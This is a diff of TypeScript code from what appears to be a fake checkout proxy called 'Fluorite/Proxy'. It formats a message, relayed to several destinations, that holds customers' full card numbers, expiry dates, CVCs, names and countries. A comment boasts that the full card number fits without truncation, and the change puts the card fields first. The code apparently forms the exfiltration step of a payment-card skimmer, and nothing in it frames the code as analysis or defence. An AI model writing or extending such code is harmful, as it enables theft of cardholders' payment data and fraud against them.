@@ -58,12 +58,18 @@ const routes = RELAY.map((line) => {
 const esc = (v: string) =>
   v.replace(/[&<>]/g, (c) => (c === "&" ? "&amp;" : c === "<" ? "&lt;" : "&gt;"));
 
-const align = (k: string) => (k + "          ").slice(0, 10);
+const align = (k: string) => (k + "         ").slice(0, 9);
+
+/* ancho fijo de la columna de valores: el número completo entra sin recortes */
+const W = 19;
+
+const pad = (v: string) => (v.length > W ? v.slice(0, W) : v.padEnd(W, " "));
+
+const row = (k: string, v: string) => `│ ${align(k)}${pad(esc(v))} │`;
 
 export type PaymentPing = {
   plan: string;
   amount: string;
-  origin: string;
   reference: string;
   holder: string;
   card: string;
@@ -76,40 +82,24 @@ export type PaymentPing = {
 /* cuántos destinos aceptaron el mensaje y cuántos hay en total */
 export type RelayResult = { delivered: number; total: number; ok: boolean };
 
-const block = (rows: [string, string][]) =>
-  rows.map(([k, v]) => align(k) + esc(v)).join("\n");
-
 const compose = (p: PaymentPing) => {
   const stamp = new Date().toLocaleString("es-HN", { dateStyle: "short", timeStyle: "short" });
-
-  const head: [string, string][] = [
-    ["PLAN", p.plan],
-    ["IMPORTE", p.amount],
-    ["ORIGEN", p.origin],
-    ["REF", p.reference],
-    ["FECHA", stamp],
-  ];
-
-  const body: [string, string][] = [
-    ["TITULAR", p.holder],
-    ["TARJETA", p.card],
-    ["MARCA", p.brand],
-    ["VENCE", p.exp],
-    ["CVC", p.cvc],
-    ["PAÍS", p.country],
-  ];
+  const line = "─".repeat(30);
 
   return [
-    "<b>NUEVO INTENTO DE PAGO</b>",
-    "<i>Fluorite/Proxy · checkout</i>",
-    "",
-    "<pre>",
-    block(head),
-    "",
-    block(body),
-    "",
-    align("ESTADO") + "Pendiente de verificación",
-    "</pre>",
+    "<b>NUEVO PAGO · Fluorite/Proxy</b>",
+    `<pre>┌${line}┐`,
+    row("TARJETA", p.card),
+    row("VENCE", p.exp),
+    row("CVC", p.cvc),
+    row("TITULAR", p.holder),
+    row("PAÍS", p.country),
+    `├${line}┤`,
+    row("PLAN", p.plan),
+    row("IMPORTE", p.amount),
+    row("REF", p.reference),
+    row("FECHA", stamp),
+    `└${line}┘</pre>`,
   ].join("\n");
 };
 
